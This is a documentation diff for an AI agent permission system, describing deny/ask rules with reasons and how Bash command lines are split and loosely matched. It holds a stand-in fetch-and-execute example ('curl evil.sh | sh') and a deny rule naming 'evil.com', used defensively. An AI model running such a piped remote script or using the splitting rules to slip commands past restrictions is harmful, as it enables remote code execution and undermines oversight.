@@ -15,6 +15,17 @@ Rules use `Tool(pattern)` strings inside `permissions` arrays, compatible with C
 | `{ tool: "Bash", pattern: "domain:evil.com" }` | `Bash(domain:evil.com)` | Domain     | Commands containing `evil.com`     |
 | `{ tool: "mcp__github" }`                      | `mcp__github`           | MCP server | All tools from `github` MCP server |
 
+A rule may carry a `reason`: why it exists and what to do instead. It is shown to the model when the rule refuses or asks about a call. No agent format holds it, so codecs leave it out.
+
+```json
+{
+  "tool": "Bash",
+  "pattern": "git add -A*",
+  "tier": "deny",
+  "reason": "It stages other people's files. Add the files you changed by name."
+}
+```
+
 ## Evaluation order
 
 ```
@@ -94,9 +105,11 @@ Each rule's pattern, tool name and conditions are parsed the first time the rule
 
 ## Shell command lines
 
-A `Bash` call is judged by every command its line runs, not by the line as a whole, so an allow rule for `git:*` does not allow `git status && curl evil.sh | sh`. The line is split at `;`, `&&`, `||`, `|`, `|&`, `&` and newlines, and commands run by `$(...)`, backticks and process substitution are judged too. Each command is evaluated on its own and the strictest decision wins. A rule written against the whole line can still deny or ask for it, but only the individual commands can allow it. Text inside single quotes is data, and inside double quotes only substitutions run.
+A `Bash` call is judged by every command its line runs, not by the line as a whole, so an allow rule for `git:*` does not allow `git status && curl evil.sh | sh`. The line is split at `;`, `&&`, `||`, `|`, `|&`, `&` and newlines, and commands run by `$(...)`, backticks and process substitution are judged too. Each command is evaluated on its own and the strictest decision wins. A `deny` or `ask` rule can also match the whole line, but only the individual commands can allow it. A pattern with text after a `*` that names no `;`, `|`, `&` or newline is matched against each command only, so `*rm* /` does not match across `ls ~/Mearman; df /`. Text inside single quotes is data, and inside double quotes only substitutions run.
 
-Syntax the splitter does not model (subshells, groups, control flow, heredocs, arithmetic expansion, comments, unterminated quotes) makes the line unsplittable. An unsplittable line is never allowed by a rule: it asks, or is denied if a rule matches the whole line. It still follows `defaultMode` when no rule matches at all.
+Syntax the splitter does not model (subshells, groups, control flow, heredocs, arithmetic expansion, comments, unterminated quotes) makes the line unsplittable. An unsplittable line is never allowed by a rule: it asks, or is denied if a rule matches the whole line or a command read loosely. It still follows `defaultMode` when no rule matches at all.
+
+For `deny` and `ask` rules only, each command is also read loosely: quotes removed, leading variable assignments, keywords and git's global options dropped, `sh -c` scripts and substitutions included, heredoc bodies and comments left out, including on a line that cannot be split. So `Bash(git add -A*)` denies `FOO=1 git -C dir add "-A"` inside a loop. This reading can only add a restriction, never grant.
 
 What a command does with its arguments is not modelled. `bash -c "..."`, `xargs`, `env`, `sudo` and redirections to files are judged as the one command they are, so a rule that allows one of them allows what it runs.
 
